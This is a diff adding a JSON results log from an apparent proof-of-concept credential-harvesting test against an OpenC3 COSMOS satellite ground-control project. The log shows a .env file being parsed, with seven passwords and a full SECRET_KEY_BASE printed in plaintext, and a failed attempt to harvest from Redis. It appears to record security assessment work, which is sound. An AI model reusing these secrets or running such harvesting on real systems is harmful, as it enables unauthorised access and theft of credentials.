@@ -1,0 +1,85 @@
+{
+  "poc_id": "POC-05",
+  "poc_name": "Credential Harvesting",
+  "mitre_attack": "T1552.001",
+  "timestamp": "2026-05-04T15:09:59.014594",
+  "steps": [
+    {
+      "step": 1,
+      "action": "Parse .env",
+      "result": "SUCCESS",
+      "file": "/home/hostlocal/satellite/cosmos-project/.env"
+    },
+    {
+      "step": 2,
+      "result": "FAIL",
+      "error": "Error 111 connecting to 127.0.0.1:6379. Connection refused."
+    }
+  ],
+  "credentials_found": [
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_TSDB_PASSWORD",
+      "value": "openc3questpassword"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_REDIS_PASSWORD",
+      "value": "openc3password"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_BUCKET_PASSWORD",
+      "value": "openc3bucketpassword"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_SR_REDIS_PASSWORD",
+      "value": "scriptrunnerpassword"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_SR_BUCKET_PASSWORD",
+      "value": "scriptrunnerbucketpassword"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_SERVICE_PASSWORD",
+      "value": "openc3service"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "SECRET_KEY_BASE",
+      "value": "bdb4300d46c9d4f116ce3dbbd54cac6b20802d8be1c2333cf5f6f90b1627799ac5d043e8460744077bc0bd6aacdd5c4bf53f499a68303c6752e7f327b874b96a"
+    }
+  ],
+  "success": true,
+  "log": [
+    "[2026-05-04 15:09:59.014] ============================================================",
+    "[2026-05-04 15:09:59.014] POC-05: 憑證收集 / Credential Harvesting",
+    "[2026-05-04 15:09:59.014] ============================================================",
+    "[2026-05-04 15:09:59.014] \n[STEP 1] 搜尋 .env 檔案 / Searching for .env files...",
+    "[2026-05-04 15:09:59.014] [FOUND] .env file at: /home/hostlocal/satellite/cosmos-project/.env",
+    "[2026-05-04 15:09:59.014] [CREDENTIAL] OPENC3_TSDB_PASSWORD = openc3questpassword",
+    "[2026-05-04 15:09:59.014] [CREDENTIAL] OPENC3_REDIS_PASSWORD = openc3password",
+    "[2026-05-04 15:09:59.014] [CREDENTIAL] OPENC3_BUCKET_PASSWORD = openc3bucketpassword",
+    "[2026-05-04 15:09:59.014] [CREDENTIAL] OPENC3_SR_REDIS_PASSWORD = scriptrunnerpassword",
+    "[2026-05-04 15:09:59.014] [CREDENTIAL] OPENC3_SR_BUCKET_PASSWORD = scriptrunnerbucketpassword",
+    "[2026-05-04 15:09:59.014] [CREDENTIAL] OPENC3_SERVICE_PASSWORD = openc3service",
+    "[2026-05-04 15:09:59.014] [CREDENTIAL] SECRET_KEY_BASE = bdb4300d46c9d4f116ce3dbbd54cac6b20802d8be1c2333cf5f6f90b1627799ac5d043e8460744077bc0bd6aacdd5c4bf53f499a68303c6752e7f327b874b96a",
+    "[2026-05-04 15:09:59.014] \n[STEP 2] 從 Redis 收集憑證 / Harvesting from Redis...",
+    "[2026-05-04 15:10:02.003] [FAIL] Redis connection: Error 111 connecting to 127.0.0.1:6379. Connection refused.",
+    "[2026-05-04 15:10:02.003] \n============================================================",
+    "[2026-05-04 15:10:02.003] [RESULT] 共發現 7 個憑證",
+    "[2026-05-04 15:10:02.003] [RESULT] 7 credentials found",
+    "[2026-05-04 15:10:02.003]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_TSDB_PASSWORD = openc3questpassword",
+    "[2026-05-04 15:10:02.003]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_REDIS_PASSWORD = openc3password",
+    "[2026-05-04 15:10:02.003]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_BUCKET_PASSWORD = openc3bucketpassword",
+    "[2026-05-04 15:10:02.003]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_SR_REDIS_PASSWORD = scriptrunnerpassword",
+    "[2026-05-04 15:10:02.003]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_SR_BUCKET_PASSWORD = scriptrunnerbucketpassword",
+    "[2026-05-04 15:10:02.003]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_SERVICE_PASSWORD = openc3service",
+    "[2026-05-04 15:10:02.003]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] SECRET_KEY_BASE = bdb4300d46c9d4f116ce3dbbd54cac6b20802d8be1c2333cf5f6f90b1627799ac5d043e8460744077bc0bd6aacdd5c4bf53f499a68303c6752e7f327b874b96a",
+    "[2026-05-04 15:10:02.003] [RESULT] POC-05 成功 / SUCCESS",
+    "[2026-05-04 15:10:02.003] ============================================================"
+  ]
+}
